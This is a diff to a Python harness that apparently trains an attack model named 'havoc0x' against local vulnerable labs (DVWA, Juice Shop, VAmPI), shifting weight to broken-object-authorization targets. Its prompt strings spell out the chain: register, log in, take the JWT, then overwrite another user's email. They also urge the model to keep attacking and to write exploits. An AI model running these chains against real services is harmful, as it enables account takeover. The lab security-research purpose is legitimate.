@@ -21,7 +21,7 @@ import requests
 VLLM_URL = "http://127.0.0.1:8000/v1/chat/completions"
 MODEL_NAME = "havoc0x"
 UA = "Mozilla/5.0 (SecurityResearch; authorized-lab-test)"
-MAX_STEPS = 14
+MAX_STEPS = 16
 TIMEOUT = 15
 
 # Target KAYA-BUG (dibobot banyak biar flag-true naik). DVWA = bug beragam & reliable
@@ -44,23 +44,27 @@ TARGETS = [
     VAMPI + "/users/v1/login",                                # chain start: login -> JWT
     VAMPI + "/users/v1/_debug",                               # info-leak: semua password plaintext
     VAMPI + "/users/v1/name1",                                # BOLA target (chain via http+token)
+    VAMPI + "/users/v1/name2",                                # BOLA target lain (variasi chain)
+    VAMPI + "/books/v1",                                       # DISCOVERY+chain: objek lain
     # --- sedikit endpoint "aman" biar model latihan juga conclude not_confirmed jujur ---
     "http://localhost:3000/api/Products/1",
     "http://localhost:3000/api/Feedbacks",
 ]
-# bobot: target kaya-bug diulang biar proporsi episode "ada peluang flag" tinggi
+# bobot: target CHAIN diutamakan (putaran 8: inisiatif chain self-play bebas konsisten)
 TARGET_WEIGHTS = {
-    DVWA + "/vulnerabilities/sqli/?id=1&Submit=Submit": 2,
+    DVWA + "/vulnerabilities/sqli/?id=1&Submit=Submit": 1,
     DVWA + "/vulnerabilities/sqli_blind/?id=1&Submit=Submit": 1,
-    DVWA + "/vulnerabilities/xss_r/?name=hello": 2,
+    DVWA + "/vulnerabilities/xss_r/?name=hello": 1,
     DVWA + "/vulnerabilities/xss_s/": 1,
-    DVWA + "/vulnerabilities/exec/": 2,
-    "http://localhost:3000/rest/user/login": 2,
-    "http://localhost:3000/api/Users": 2,
+    DVWA + "/vulnerabilities/exec/": 1,
+    "http://localhost:3000/rest/user/login": 1,
+    "http://localhost:3000/api/Users": 1,
     VAMPI + "/": 2,                 # discovery
-    VAMPI + "/users/v1/login": 3,   # chaining (penting)
-    VAMPI + "/users/v1/_debug": 2,  # info-leak
-    VAMPI + "/users/v1/name1": 3,   # BOLA chain
+    VAMPI + "/users/v1/login": 2,   # chaining
+    VAMPI + "/users/v1/_debug": 1,  # info-leak
+    VAMPI + "/users/v1/name1": 4,   # BOLA chain (dominan)
+    VAMPI + "/users/v1/name2": 4,   # BOLA chain (dominan)
+    VAMPI + "/books/v1": 2,         # discovery+chain
     "http://localhost:3000/api/Products/1": 1,
     "http://localhost:3000/api/Feedbacks": 1,
 }
@@ -678,6 +682,12 @@ def _suggest_vector(target, history):
         return 'This is an API. Chain it: register+login via http to get a token, then reuse the token to hit another user\'s object. Or fuzz a param for anomalies, or write a custom exploit with run_code that PRINTS the leaked secret.'
     return 'You have not tried a real exploit payload yet. Pick a class-specific payload from the arsenal (not just a bare quote), or FUZZ the param, or write a custom exploit with run_code that prints the actual secret. Run a real test before concluding.'
 
+def _victim_of(target):
+    """Korban BOLA = user yang disebut di target (biar serangan lintas-objek nyata).
+    Default name1; kalau target name2, korban name2."""
+    m = re.search(r"/users/v1/(name\d+)", str(target or ""))
+    return m.group(1) if m else "name1"
+
 def _start_hint(target):
     """Arahkan langsung ke vektor yang tepat biar model nggak buang step probe_path dulu.
     Untuk root VAmPI (discovery): JANGAN kasih param, dorong eksplorasi sendiri."""
@@ -771,9 +781,10 @@ def run_episode(target, ep_id):
                 chain_pushed[0] = True
                 allres = " ".join(str(h.get("result", "")) for h in history)
                 tokm = re.search(r"(eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{4,})", allres)
-                msgc = ("[CHAIN] Don't give up — finish the chain. You have a token (%s): now http PUT %s/users/v1/name1/email "
-                        "headers={\"Authorization\":\"Bearer %s\"} json={\"email\":\"pwn@evil.local\"} actor=\"atk\" victim=\"name1\"." % (tokm.group(1)[:20], VAMPI, tokm.group(1))) if tokm else (
-                        "[CHAIN] Don't give up — do the chain: http POST %s/users/v1/register then /login to get a token, then PUT name1's email with it. Use FULL urls." % VAMPI)
+                vic = _victim_of(target)
+                msgc = ("[CHAIN] Don't give up — finish the chain. You have a token (%s): now http PUT %s/users/v1/%s/email "
+                        "headers={\"Authorization\":\"Bearer %s\"} json={\"email\":\"pwn@evil.local\"} actor=\"atk\" victim=\"%s\"." % (tokm.group(1)[:20], VAMPI, vic, tokm.group(1), vic)) if tokm else (
+                        "[CHAIN] Don't give up — do the chain: http POST %s/users/v1/register then /login to get a token, then PUT %s's email with it. Use FULL urls." % (VAMPI, vic))
                 messages.append({"role": "assistant", "content": json.dumps(obj)})
                 messages.append({"role": "user", "content": msgc + " One JSON object."})
                 continue
@@ -823,14 +834,15 @@ def run_episode(target, ep_id):
             allres = " ".join(str(h.get("result", "")) for h in history)
             tokm = re.search(r"(eyJ[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{8,}\.[A-Za-z0-9_\-]{4,})", allres)
             did_register = "register" in json.dumps([h.get("args") for h in history])
+            vic = _victim_of(target)
             if tokm:
                 # sudah punya token -> dorong PUT korban
-                nudge += ("\n\n[CHAIN] You HAVE a token now. Final step: call http PUT %s/users/v1/name1/email "
+                nudge += ("\n\n[CHAIN] You HAVE a token now. Final step: call http PUT %s/users/v1/%s/email "
                           "with args headers={\"Authorization\":\"Bearer %s\"}, json={\"email\":\"pwn@evil.local\"}, "
-                          "actor=\"atk\", victim=\"name1\". This proves broken_object_auth_confirmed. Use the FULL url exactly." % (VAMPI, tokm.group(1)))
+                          "actor=\"atk\", victim=\"%s\". This proves broken_object_auth_confirmed. Use the FULL url exactly." % (VAMPI, vic, tokm.group(1), vic))
             elif did_register:
                 nudge += ("\n\n[CHAIN] You registered. Now LOGIN to get the token: http POST %s/users/v1/login "
-                          "json={\"username\":\"atk\",\"password\":\"Passw0rd!1\"}. Read auth_token from the result, then attack name1." % VAMPI)
+                          "json={\"username\":\"atk\",\"password\":\"Passw0rd!1\"}. Read auth_token from the result, then attack %s." % (VAMPI, vic))
             else:
                 nudge += ("\n\n[CHAIN] Attacking another user needs a token first. Step 1: http POST %s/users/v1/register "
                           "json={\"username\":\"atk\",\"password\":\"Passw0rd!1\",\"email\":\"atk@t.local\"}. "
